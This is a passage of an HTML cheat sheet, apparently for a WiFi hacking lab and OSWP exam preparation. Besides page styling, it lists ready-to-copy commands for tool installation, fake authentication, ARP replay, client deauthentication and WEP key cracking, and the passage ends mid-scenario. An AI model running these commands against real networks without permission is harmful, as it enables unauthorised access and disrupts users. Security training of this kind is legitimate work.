@@ -1,0 +1,1978 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>WiFiChallenge Cheat Sheet — Batch 1 (00–17)</title>
+<style>
+:root{
+  --bg:#f8f4eb;--surface:#fffdf7;--surface-2:#f1ebdc;--surface-3:#e9e2cf;
+  --fg:#1a1a1a;--muted:#6b6b6b;--faint:#9a927f;--border:#e4ddcc;--border-2:#d6ccb4;
+  --accent:#1f7a5c;--accent-ink:#155c45;--accent-wash:#e4f0ea;--ok:#2f7d5e;--warn:#b4791b;
+  --c-recon:#5a6b2f;--c-open:#b85c38;--c-wep:#a8392b;--c-wpa2psk:#2f7d5e;--c-wpa3sae:#4a5c9e;--c-entrecon:#8a5a1f;--c-entcred:#8a5a1f;--c-entspray:#9a6a2a;--c-entrelay:#7a5420;--c-entphish:#8a4a2a;--c-entcert:#6a5030;--c-wps:#2f7d5e;--c-crackutil:#5a6b2f;--c-enttech:#8a5a1f;--c-filters:#4a5c9e;--c-setup:#5f5f5f;
+  --head:"Space Grotesk","Geist",system-ui,sans-serif;--body:system-ui,-apple-system,"Inter",sans-serif;
+  --mono:ui-monospace,"JetBrains Mono","SFMono-Regular",Menlo,Consolas,monospace;
+  --sh:0 1px 1px rgba(60,50,30,.03),0 10px 22px -18px rgba(60,50,30,.30);color-scheme:light;
+}
+*{box-sizing:border-box}html,body{margin:0}
+body{background:var(--bg);color:var(--fg);font-family:var(--body);line-height:1.55;background-image:radial-gradient(circle at 1px 1px,rgba(120,100,60,.05) 1px,transparent 0);background-size:22px 22px}
+header{position:sticky;top:0;z-index:40;background:color-mix(in srgb,var(--bg) 92%,transparent);backdrop-filter:blur(8px);border-bottom:1px solid var(--border)}
+.bar{max-width:1040px;margin:0 auto;padding:10px 16px;display:flex;align-items:center;gap:12px}
+.brand{display:flex;align-items:center;gap:9px;background:none;border:0;color:inherit;cursor:pointer;padding:0;font:inherit;flex:none}
+.brand svg{width:20px;height:20px}.brand b{font-family:var(--mono);font-weight:700;font-size:.9rem}.brand b i{color:var(--accent);font-style:normal}
+.search{flex:1;min-width:0;position:relative}
+.search input{width:100%;background:var(--surface);border:1px solid var(--border-2);border-radius:11px;padding:9px 12px 9px 34px;color:var(--fg);font-family:var(--mono);font-size:.82rem}
+.search input:focus{outline:2px solid var(--accent);border-color:transparent}
+.search>svg{position:absolute;left:11px;top:50%;transform:translateY(-50%);opacity:.45}
+.results{position:absolute;top:calc(100% + 7px);left:0;right:0;background:var(--surface);border:1px solid var(--border-2);border-radius:12px;box-shadow:var(--sh);padding:6px;max-height:60vh;overflow:auto;z-index:50}
+.results button{width:100%;display:flex;align-items:center;gap:10px;background:none;border:0;cursor:pointer;padding:8px 10px;border-radius:9px;text-align:left;font:inherit;color:inherit}
+.results button:hover{background:var(--surface-2)}
+.results .ty{font-family:var(--mono);font-size:.58rem;letter-spacing:.08em;text-transform:uppercase;color:var(--faint);border:1px solid var(--border);border-radius:5px;padding:2px 6px}
+.results .lb{font-weight:500;font-size:.88rem}.results .sb{font-family:var(--mono);font-size:.7rem;color:var(--muted);margin-left:auto}
+.wrap{max-width:1040px;margin:0 auto;padding:0 16px 60px}
+.vars{position:sticky;top:54px;z-index:30;margin:14px 0 0;background:var(--surface);border:1px solid var(--border-2);border-radius:12px;box-shadow:var(--sh)}
+.vars summary{cursor:pointer;list-style:none;padding:10px 14px;font-family:var(--mono);font-size:.74rem;color:var(--accent-ink);display:flex;align-items:center;gap:8px}
+.vars summary::-webkit-details-marker{display:none}.vars summary .cnt{color:var(--faint)}
+.vgrid{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:8px;padding:0 14px 14px}
+.vfield{display:flex;flex-direction:column;gap:3px}
+.vfield label{font-family:var(--mono);font-size:.6rem;letter-spacing:.08em;text-transform:uppercase;color:var(--faint)}
+.vfield input{background:var(--surface-2);border:1px solid var(--border);border-radius:7px;padding:6px 8px;font-family:var(--mono);font-size:.76rem;color:var(--fg)}
+.vfield input:focus{outline:1.5px solid var(--accent);border-color:transparent}
+.prompt{font-family:var(--mono);font-size:.76rem;color:var(--muted);margin:16px 0 0}.prompt .pr{color:var(--accent)}
+.crumb{display:flex;align-items:center;gap:7px;flex-wrap:wrap;margin:16px 0 0;font-family:var(--mono);font-size:.76rem}
+.crumb button{background:none;border:0;cursor:pointer;color:var(--accent);font:inherit;padding:0}.crumb button:hover{text-decoration:underline}
+.crumb .here{color:var(--fg)}.crumb .sep{color:var(--faint)}
+.back{display:inline-flex;align-items:center;gap:7px;background:var(--surface);border:1px solid var(--border-2);border-radius:10px;padding:8px 13px;cursor:pointer;font-family:var(--mono);font-size:.78rem;color:var(--fg);margin:18px 0 0}
+.back:hover{border-color:var(--accent);color:var(--accent-ink)}
+.exambtn{flex:none;background:var(--surface-2);border:1px solid var(--border-2);border-radius:10px;padding:8px 11px;font-family:var(--mono);font-size:.7rem;color:var(--muted);cursor:pointer;white-space:nowrap}
+body.exam .exambtn{background:var(--accent);color:#fff;border-color:var(--accent)}
+.copyall{display:none;align-items:center;gap:7px;margin:16px 0 0;background:var(--accent);color:#fff;border:0;border-radius:10px;padding:10px 15px;font-family:var(--mono);font-size:.8rem;cursor:pointer}
+body.exam .copyall{display:inline-flex}
+body.exam .step.shortcut{display:none}
+.dmap{margin:22px 0 0;background:var(--surface);border:1px solid var(--border);border-left:4px solid var(--accent);border-radius:14px;padding:14px 18px;box-shadow:var(--sh)}
+.dmap h2{font-family:var(--head);font-size:1.05rem;margin:0 0 8px}
+.dmap ul{margin:0;padding-left:18px;display:flex;flex-direction:column;gap:7px}
+.dmap li{font-size:.9rem;color:#4a443a}
+.dmap code{font-family:var(--mono);background:var(--surface-2);padding:1px 5px;border-radius:5px;font-size:.85em}
+.dmap b{color:var(--accent-ink)}
+.chkbtn{flex:none;background:var(--surface-2);border:1px solid var(--border-2);border-radius:10px;padding:8px 11px;font-family:var(--mono);font-size:.7rem;color:var(--muted);cursor:pointer;white-space:nowrap}
+.chkbtn:hover{border-color:var(--accent);color:var(--accent-ink)}
+.prog{font-family:var(--mono);font-size:.72rem;color:var(--muted)}
+.stat{flex:none;margin-left:auto;border:1px solid var(--border-2);background:var(--surface-2);color:var(--muted);border-radius:8px;padding:3px 9px;font-family:var(--mono);font-size:.68rem;cursor:pointer;white-space:nowrap}
+.stat.ok{background:#2f7d5e;color:#fff;border-color:#2f7d5e}
+.stat.fail{background:#b5452f;color:#fff;border-color:#b5452f}
+.runbar{display:flex;align-items:center;gap:12px;margin:12px 0;flex-wrap:wrap}
+.chk-cls{font-family:var(--head);font-weight:700;margin:18px 0 6px;font-size:1.02rem;border-bottom:2px solid var(--pc);padding-bottom:3px}
+.chk-sc{border:1px solid var(--border);border-radius:12px;margin:8px 0;overflow:hidden;background:var(--surface)}
+.chk-sc>summary{cursor:pointer;padding:9px 13px;font-family:var(--head);font-weight:600;list-style:none;display:flex;align-items:center;gap:12px}
+.chk-sc>summary::-webkit-details-marker{display:none}
+.chk-sc>summary::before{content:"▸";color:var(--muted)}
+.chk-sc[open]>summary::before{content:"▾"}
+.chk-open{margin-left:auto;color:var(--accent-ink);font-family:var(--mono);font-size:.72rem;cursor:pointer}
+.chk-row{display:flex;align-items:flex-start;gap:8px;padding:8px 13px;border-top:1px solid var(--border)}
+.chk-row .cmd{flex:1;min-width:0;margin:0}
+.chk-row>.n{flex:none;color:var(--muted);font-family:var(--mono);font-size:.7rem;min-width:2em;padding-top:9px}
+.chk-row>.stat{align-self:center;margin-left:0}
+.pbar{position:sticky;top:0;z-index:50;display:flex;gap:6px;overflow-x:auto;padding:8px max(16px,env(safe-area-inset-left,0px));background:var(--surface);border-bottom:1px solid var(--border);box-shadow:var(--sh)}
+.pbar .pb{flex:none;background:var(--surface-2);border:1px solid var(--border-2);border-radius:999px;padding:6px 13px;font-family:var(--mono);font-size:.74rem;color:var(--ink);cursor:pointer;white-space:nowrap}
+.pbar .pb:hover{border-color:var(--accent);color:var(--accent-ink);background:var(--bg)}
+.pbar .pb.home{font-weight:700}
+.protos{margin:6px 0 20px}
+.proto-h{font-family:var(--head);font-weight:700;margin:0 0 8px}
+.pgrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(185px,1fr));gap:8px}
+.pcard{text-align:left;background:var(--surface);border:1px solid var(--border);border-left:4px solid var(--pc);border-radius:12px;padding:11px 13px;cursor:pointer;display:flex;flex-direction:column;gap:4px}
+.pcard:hover{border-color:var(--pc)}
+.pcard b{font-family:var(--head);font-size:.95rem}
+.pcard span{font-size:.8rem;color:var(--muted)}
+.play-phase{margin:14px 0;border-left:3px solid var(--pc,var(--accent));padding-left:12px}
+.ph-h{font-family:var(--head);font-weight:700;font-size:1.02rem;margin:6px 0 8px;display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.ph-note{font-weight:400;font-family:var(--mono);font-size:.72rem;color:var(--muted)}
+.ph-src{margin-left:auto;font-family:var(--mono);font-size:.72rem;color:var(--accent-ink);cursor:pointer;border:1px solid var(--border-2);border-radius:8px;padding:2px 8px}
+h1{font-family:var(--head);font-weight:700;font-size:clamp(1.6rem,4.4vw,2.3rem);line-height:1.05;margin:10px 0 0;text-wrap:balance}
+.lede{color:var(--muted);max-width:66ch;margin:10px 0 0}
+.cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:16px;margin:22px 0 0}
+.card{position:relative;text-align:left;background:var(--surface);border:1px solid var(--border);border-top:3px solid var(--pc,var(--accent));border-radius:15px;padding:16px;cursor:pointer;font:inherit;color:inherit;box-shadow:var(--sh);transition:transform .15s;min-width:0}
+.card:hover{transform:translateY(-3px)}
+.card .cn{font-family:var(--head);font-weight:700;font-size:1.05rem;color:var(--pc)}
+.card .cds{font-size:.85rem;color:var(--muted);margin-top:8px}
+.card .cnum{font-family:var(--mono);font-size:.62rem;color:var(--faint);margin-top:11px;border-top:1px dashed var(--border);padding-top:8px;display:flex;gap:8px;flex-wrap:wrap}
+.tag{font-family:var(--mono);font-size:.58rem;letter-spacing:.05em;text-transform:uppercase;padding:2px 6px;border-radius:5px;font-weight:700}
+.tag.ok{background:var(--accent-wash);color:var(--accent-ink)}.tag.pend{background:#f6ecd6;color:var(--warn)}
+.flagbox.pend{border-left-color:var(--warn)}
+.chip{display:inline-flex;gap:6px;font-family:var(--mono);font-size:.64rem;padding:4px 9px;border-radius:7px;background:var(--surface-2);color:var(--muted);border:1px solid var(--border)}
+.meta-row{display:flex;flex-wrap:wrap;gap:8px;margin-top:14px}
+.flagbox{margin-top:16px;border:1px solid var(--border-2);border-left:4px solid var(--ok);border-radius:12px;background:var(--surface);padding:12px 15px}
+.flagbox .k{font-family:var(--mono);font-size:.62rem;letter-spacing:.09em;text-transform:uppercase;color:var(--faint)}
+.flagbox .v{font-family:var(--mono);font-size:1.05rem;color:var(--accent-ink);margin-top:3px;word-break:break-all}
+.reset-block{margin-top:16px;border:1px dashed var(--accent);border-radius:12px;background:var(--accent-wash);overflow:hidden}
+.reset-block .rh{padding:9px 14px;font-family:var(--mono);font-size:.68rem;letter-spacing:.08em;text-transform:uppercase;color:var(--accent-ink);border-bottom:1px solid var(--border)}
+.kit{margin-top:14px;border:1px solid var(--border-2);border-radius:12px;background:var(--surface-2);overflow:hidden}
+.kit .kh{padding:8px 14px;font-family:var(--mono);font-size:.66rem;letter-spacing:.07em;text-transform:uppercase;color:var(--c-open);border-bottom:1px solid var(--border)}
+.step{margin-top:14px;border:1px solid var(--border);border-radius:12px;background:var(--surface);overflow:hidden}
+.step.term{border-color:color-mix(in srgb,var(--warn) 55%,var(--border));animation:glow 2.2s ease-in-out infinite}
+@keyframes glow{0%,100%{box-shadow:0 0 0 0 rgba(180,121,27,0)}50%{box-shadow:0 0 14px -2px rgba(180,121,27,.55)}}
+.step .sh{display:flex;align-items:center;gap:9px;padding:9px 13px;border-bottom:1px solid var(--border);flex-wrap:wrap}
+.step .n{font-family:var(--mono);font-size:.68rem;color:var(--pc,var(--accent));border:1px solid var(--border-2);border-radius:6px;padding:2px 7px}
+.step .lbl{font-family:var(--head);font-weight:600;font-size:.92rem}
+.step .badges{margin-left:auto;display:flex;gap:6px;flex-wrap:wrap}
+.b-term{font-family:var(--mono);font-size:.58rem;text-transform:uppercase;background:#f6ecd6;color:var(--warn);border-radius:6px;padding:3px 7px;font-weight:700}
+.cmd{position:relative}.cmd pre{margin:0;overflow-x:auto;padding:12px 13px;background:#1c1f17}
+.cmd pre code{font-family:var(--mono);font-size:.8rem;line-height:1.65;color:#e9ecd9;white-space:pre;display:block}
+.cmd .copy{position:absolute;top:8px;right:8px;font-family:var(--mono);font-size:.62rem;color:#bcae86;background:#2a2d22;border:1px solid #3a3d30;border-radius:6px;padding:4px 8px;cursor:pointer}
+.cmd .copy:hover,.cmd .copy.ok{color:#8af4cd;border-color:#8af4cd}
+.ww{padding:10px 13px;font-size:.88rem;color:#4a443a;display:flex;gap:8px}.ww .q{font-family:var(--mono);color:var(--accent);flex:none}
+.succ{padding:0 13px 11px;font-family:var(--mono);font-size:.72rem;color:var(--muted)}.succ b{color:var(--ok)}
+footer{margin-top:30px;border-top:1px solid var(--border);padding-top:15px;color:var(--faint);font-family:var(--mono);font-size:.72rem}
+#stage{display:flex;flex-direction:column;width:100%}.view{display:flex;flex-direction:column;width:100%}
+@media(max-width:520px){.cards{grid-template-columns:1fr}}
+@media(prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+.subbar{display:flex;align-items:center;gap:12px;margin:14px 0 8px;font-family:var(--mono);flex-wrap:wrap}
+.subprompt{color:var(--accent-ink);font-weight:700;font-size:.92rem}
+.subframe{width:100%;height:calc(100vh - 170px);min-height:620px;border:1px solid var(--border);border-radius:12px;background:#0d1117}
+#subpage{padding:0 max(16px,env(safe-area-inset-left,0px)) 40px}
+</style>
+</head>
+<body>
+<header><div class="bar">
+  <button class="brand" id="home"><svg viewBox="0 0 24 24" fill="none" stroke="var(--accent)" stroke-width="2" stroke-linecap="round"><path d="M12 20h.01"/><path d="M8.5 16.5a5 5 0 0 1 7 0"/><path d="M5 13a10 10 0 0 1 14 0"/><path d="M2 9.5a15 15 0 0 1 20 0"/></svg><b>cybershells<i>:~$</i> batch1 00–17</b></button>
+  <div class="search"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><circle cx="11" cy="11" r="7"/><path d="m20 20-3-3"/></svg>
+  <input id="q" type="search" placeholder="search class / challenge / SSID / flag…" autocomplete="off" spellcheck="false"><div class="results" id="results" hidden></div></div>
+  <button id="exam" class="exambtn" title="Exam Mode: zero-typing (Copy ALL + hide non-OSWP shortcuts)">Exam: OFF</button>
+  <button id="checklist" class="chkbtn" title="Checklist / runner — every command, tick as you try">☑ Checklist</button><span class="prog" id="gprog"></span>
+</div></header>
+<nav class="pbar" id="pbar"><button class="pb home" data-nav="">⌂ Home</button><button class="pb" data-nav="/proto/open">Open</button><button class="pb" data-nav="/proto/wep">WEP</button><button class="pb" data-nav="/proto/wps">WPS</button><button class="pb" data-nav="/proto/wpa2psk">WPA2-PSK</button><button class="pb" data-nav="/proto/wpa3">WPA3-SAE</button><button class="pb" data-nav="/proto/ent">WPA2-Enterprise</button><button class="pb" data-nav="/proto/ent3">WPA3-Enterprise</button><button class="pb" data-nav="/oswp2">📄 OSWP cheatsheet</button><button class="pb" data-nav="/checklist">☑ Checklist</button></nav>
+<div class="wrap">
+  <details class="vars" id="varsPanel" open><summary>⚙ Variables <span class="cnt" id="vcnt"></span> — edit once, every command rewrites live</summary><div class="vgrid" id="vgrid"></div></details>
+  <div id="stage"></div>
+<div id="subpage" hidden><div class="subbar"><span class="subprompt">mahdiesta@cybershells.com:~#</span><button class="back" id="suback">‹ back to sheet</button></div><iframe id="subframe" class="subframe" title="OSWP cheatsheet" sandbox="allow-scripts allow-same-origin allow-popups" srcdoc="&lt;!DOCTYPE html&gt;
+&lt;html lang=&quot;en&quot;&gt;
+&lt;head&gt;
+&lt;meta charset=&quot;UTF-8&quot;&gt;
+&lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1.0&quot;&gt;
+&lt;title&gt;OSWP Exam Cheatsheet&lt;/title&gt;
+&lt;style&gt;
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#0d1117;--card:#161b22;--border:#30363d;--text:#c9d1d9;--dim:#8b949e;--accent:#58a6ff;--green:#3fb950;--red:#f85149;--orange:#d29922;--purple:#bc8cff;--code-bg:#0d1117;--highlight:#1f6feb22}
+body{background:var(--bg);color:var(--text);font-family:'Segoe UI',system-ui,-apple-system,sans-serif;line-height:1.6;padding:0}
+h1{text-align:center;padding:24px 16px 8px;font-size:1.6rem;color:#fff}
+h1 small{display:block;font-size:.75rem;color:var(--dim);font-weight:400;margin-top:4px}
+
+/* Global Params */
+#params{background:var(--card);border-bottom:1px solid var(--border);padding:16px;position:sticky;top:0;z-index:100}
+#params .grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:8px;max-width:1200px;margin:0 auto}
+#params label{display:flex;flex-direction:column;font-size:.7rem;color:var(--dim);text-transform:uppercase;letter-spacing:.5px}
+#params input{margin-top:2px;background:var(--bg);border:1px solid var(--border);color:#fff;padding:6px 8px;border-radius:4px;font-family:'Cascadia Code','Fira Code',monospace;font-size:.85rem}
+#params input:focus{outline:none;border-color:var(--accent)}
+#params input::placeholder{color:#484f58}
+
+/* Scenario nav */
+#nav{max-width:1200px;margin:16px auto;padding:0 16px;display:flex;flex-wrap:wrap;gap:6px}
+.nav-btn{background:var(--card);border:1px solid var(--border);color:var(--text);padding:6px 12px;border-radius:6px;cursor:pointer;font-size:.8rem;transition:.15s}
+.nav-btn:hover,.nav-btn.active{background:var(--accent);color:#fff;border-color:var(--accent)}
+.nav-btn.wep{border-left:3px solid var(--orange)}
+.nav-btn.wpa{border-left:3px solid var(--green)}
+.nav-btn.wpa3{border-left:3px solid var(--purple)}
+.nav-btn.ent{border-left:3px solid var(--red)}
+.nav-btn.wps{border-left:3px solid var(--accent)}
+.nav-btn.open{border-left:3px solid var(--dim)}
+.nav-btn.recon{border-left:3px solid #79c0ff}
+.nav-btn.ref{border-left:3px solid var(--text)}
+
+/* Scenarios */
+#scenarios{max-width:1200px;margin:0 auto;padding:0 16px 60px}
+.scenario{display:none;margin-top:16px}
+.scenario.active{display:block}
+.scenario-title{font-size:1.2rem;color:#fff;margin-bottom:4px}
+.scenario-desc{color:var(--dim);font-size:.85rem;margin-bottom:16px}
+
+/* Steps */
+.step{background:var(--card);border:1px solid var(--border);border-radius:8px;margin-bottom:12px;overflow:hidden}
+.step-header{display:flex;align-items:center;gap:8px;padding:10px 14px;border-bottom:1px solid var(--border);cursor:default}
+.step-num{background:var(--accent);color:#fff;width:24px;height:24px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:.75rem;font-weight:700;flex-shrink:0}
+.step-title{font-size:.9rem;font-weight:600}
+.step-note{color:var(--dim);font-size:.75rem;margin-left:auto}
+
+.step-body{padding:12px 14px}
+.cmd-block{position:relative;margin-bottom:8px}
+.cmd-block .label{font-size:.7rem;color:var(--dim);margin-bottom:2px;text-transform:uppercase;letter-spacing:.3px}
+.cmd{background:var(--code-bg);border:1px solid var(--border);border-radius:4px;padding:8px 40px 8px 10px;font-family:'Cascadia Code','Fira Code',monospace;font-size:.82rem;color:var(--green);white-space:pre-wrap;word-break:break-all;line-height:1.5}
+.cmd .param{color:var(--accent);font-weight:700}
+.copy-btn{position:absolute;top:6px;right:6px;background:var(--border);border:none;color:var(--text);padding:3px 8px;border-radius:3px;cursor:pointer;font-size:.7rem;opacity:.6;transition:.15s}
+.copy-btn:hover{opacity:1;background:var(--accent);color:#fff}
+
+.conf-block{background:var(--code-bg);border:1px solid var(--border);border-radius:4px;padding:10px;font-family:'Cascadia Code','Fira Code',monospace;font-size:.8rem;color:var(--orange);white-space:pre-wrap;line-height:1.5;position:relative;margin-bottom:8px}
+.conf-block .param{color:var(--accent);font-weight:700}
+
+.note{background:#1c2128;border-left:3px solid var(--orange);padding:8px 12px;font-size:.8rem;color:var(--dim);margin-bottom:8px;border-radius:0 4px 4px 0}
+.note.tip{border-left-color:var(--green)}
+.note.warn{border-left-color:var(--red)}
+
+.terminal-label{font-size:.7rem;color:var(--red);font-weight:700;margin-bottom:4px;text-transform:uppercase;letter-spacing:.5px}
+
+footer{text-align:center;padding:20px;color:var(--dim);font-size:.75rem;border-top:1px solid var(--border)}
+&lt;/style&gt;
+&lt;/head&gt;
+&lt;body&gt;
+
+&lt;h1&gt;OSWP Exam Cheatsheet&lt;small&gt;Full attack flows with global parameters - Reset to IP&lt;/small&gt;&lt;/h1&gt;
+
+&lt;div id=&quot;params&quot;&gt;
+&lt;div class=&quot;grid&quot;&gt;
+&lt;label&gt;Interface (managed)&lt;input id=&quot;p_iface&quot; placeholder=&quot;wlan0&quot; value=&quot;wlan0&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Monitor Interface&lt;input id=&quot;p_mon&quot; placeholder=&quot;wlan0mon&quot; value=&quot;wlan0mon&quot;&gt;&lt;/label&gt;
+&lt;label&gt;2nd Interface&lt;input id=&quot;p_iface2&quot; placeholder=&quot;wlan1&quot; value=&quot;wlan1&quot;&gt;&lt;/label&gt;
+&lt;label&gt;ESSID&lt;input id=&quot;p_essid&quot; placeholder=&quot;TargetNetwork&quot;&gt;&lt;/label&gt;
+&lt;label&gt;BSSID&lt;input id=&quot;p_bssid&quot; placeholder=&quot;AA:BB:CC:DD:EE:FF&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Channel&lt;input id=&quot;p_channel&quot; placeholder=&quot;6&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Your MAC&lt;input id=&quot;p_mac&quot; placeholder=&quot;00:11:22:33:44:55&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Client MAC&lt;input id=&quot;p_client&quot; placeholder=&quot;FF:EE:DD:CC:BB:AA&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Cracked Password&lt;input id=&quot;p_pass&quot; placeholder=&quot;password123&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Wordlist&lt;input id=&quot;p_wordlist&quot; placeholder=&quot;/usr/share/wordlists/rockyou.txt&quot; value=&quot;/usr/share/wordlists/rockyou.txt&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Capture File&lt;input id=&quot;p_cap&quot; placeholder=&quot;capture&quot; value=&quot;capture&quot;&gt;&lt;/label&gt;
+&lt;label&gt;Enterprise Identity&lt;input id=&quot;p_identity&quot; placeholder=&quot;DOMAIN\\user&quot;&gt;&lt;/label&gt;
+&lt;/div&gt;
+&lt;/div&gt;
+
+&lt;div id=&quot;nav&quot;&gt;&lt;/div&gt;
+&lt;div id=&quot;scenarios&quot;&gt;&lt;/div&gt;
+
+&lt;footer&gt;OSWP Exam Quick Reference - All flows: Kill &amp;rarr; Monitor &amp;rarr; Attack &amp;rarr; Crack &amp;rarr; .conf &amp;rarr; Connect &amp;rarr; IP &amp;nbsp;|&amp;nbsp; Includes: WEP (ARP/Frag/Chop/SKA/Caffe Latte/Hirte) &amp;bull; WPA/WPA2 (Handshake/PMKID) &amp;bull; WPA3 &amp;bull; WPS &amp;bull; Enterprise &amp;bull; Recon&lt;/footer&gt;
+
+&lt;script&gt;
+// ---- DATA ----
+const scenarios = [
+
+// ===================== TOOL INSTALLATION =====================
+{
+id:&quot;install-tools&quot;, cat:&quot;ref&quot;, title:&quot;Install Required Tools&quot;, desc:&quot;All tool/package installation commands needed for OSWP attacks.&quot;,
+steps:[
+{title:&quot;Core Tools (apt)&quot;,cmds:[
+{c:&quot;sudo apt update&quot;},
+{c:&quot;sudo apt install -y aircrack-ng&quot;},
+{c:&quot;sudo apt install -y hashcat&quot;},
+{c:&quot;sudo apt install -y asleap&quot;},
+{c:&quot;sudo apt install -y john&quot;},
+{c:&quot;sudo apt install -y macchanger&quot;},
+{c:&quot;sudo apt install -y bettercap&quot;},
+{c:&quot;sudo apt install -y mdk4&quot;},
+{c:&quot;sudo apt install -y hcxdumptool hcxtools&quot;,note:&quot;for PMKID / hcxpcapngtool&quot;},
+{c:&quot;sudo apt install -y bully&quot;,note:&quot;WPS alternative to reaver&quot;},
+{c:&quot;sudo apt install -y reaver&quot;},
+{c:&quot;sudo apt install -y freeradius freeradius-utils&quot;,note:&quot;for enterprise cert generation&quot;},
+{c:&quot;sudo apt install -y nmap wireshark tshark&quot;},
+]},
+{title:&quot;hostapd-mana (compile from source)&quot;,cmds:[
+{c:&quot;sudo apt install -y libssl-dev libnl-3-dev libnl-genl-3-dev&quot;},
+{c:&quot;git clone https://github.com/sensepost/hostapd-mana.git&quot;},
+{c:&quot;cd hostapd-mana/hostapd&quot;},
+{c:&quot;make -j4&quot;},
+{c:&quot;sudo make install&quot;},
+]},
+{title:&quot;eaphammer&quot;,cmds:[
+{c:&quot;git clone https://github.com/s0lst1c3/eaphammer.git&quot;},
+{c:&quot;cd eaphammer&quot;},
+{c:&quot;sudo ./kali-setup&quot;,note:&quot;installs dependencies on Kali&quot;},
+]},
+{title:&quot;berate_ap + wpa_sycophant (relay)&quot;,cmds:[
+{c:&quot;git clone https://github.com/sensepost/berate_ap.git ~/tools/berate_ap&quot;},
+{c:&quot;git clone https://github.com/sensepost/wpa_sycophant.git ~/tools/wpa_sycophant&quot;},
+]},
+]},
+
+// ===================== OPEN =====================
+{
+id:&quot;open&quot;, cat:&quot;open&quot;, title:&quot;Open Network&quot;, desc:&quot;No encryption. Connect directly.&quot;,
+steps:[
+{title:&quot;Kill &amp; Reset&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+{c:&quot;sudo airmon-ng stop {mon}&quot;,note:&quot;if already in monitor&quot;},
+{c:&quot;sudo service NetworkManager start&quot;,note:&quot;if needed&quot;},
+]},
+{title:&quot;Scan Networks&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer {mon}&quot;},
+]},
+{title:&quot;Write open.conf&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    scan_ssid=1
+    key_mgmt=NONE
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c open.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WEP WITH CLIENTS =====================
+{
+id:&quot;wep-clients&quot;, cat:&quot;wep&quot;, title:&quot;WEP + Clients (ARP Replay)&quot;, desc:&quot;WEP OPN with connected clients. Fake auth + ARP replay + crack.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Scan for Target&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Capture Packets&quot;, note:&quot;keep running&quot;,cmds:[
+{c:&quot;sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}&quot;},
+]},
+{title:&quot;Fake Authentication&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -1 0 -a {bssid} -h {mac} -e \&quot;{essid}\&quot; {mon}&quot;},
+]},
+{title:&quot;ARP Replay Attack&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng --arpreplay -b {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Deauth Client (trigger ARP)&quot;, note:&quot;new terminal, optional&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}&quot;},
+]},
+{title:&quot;Crack (wait for ~20k+ IVs in #Data)&quot;,cmds:[
+{c:&quot;sudo aircrack-ng {cap}-01.cap&quot;},
+{c:&quot;sudo aircrack-ng -w {wordlist} {cap}-01.cap&quot;,note:&quot;if statistical fails&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wep.conf&quot;, note:&quot;use hex key WITHOUT colons, lowercase&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wep.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WEP FRAGMENTATION =====================
+{
+id:&quot;wep-frag&quot;, cat:&quot;wep&quot;, title:&quot;WEP No Clients (Fragmentation)&quot;, desc:&quot;WEP OPN without clients. Fake auth + fragmentation + forge ARP + inject.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Get Your MAC&quot;,cmds:[
+{c:&quot;macchanger --show {mon}&quot;},
+]},
+{title:&quot;Scan for Target&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Capture Packets&quot;, note:&quot;keep running&quot;,cmds:[
+{c:&quot;sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}&quot;},
+]},
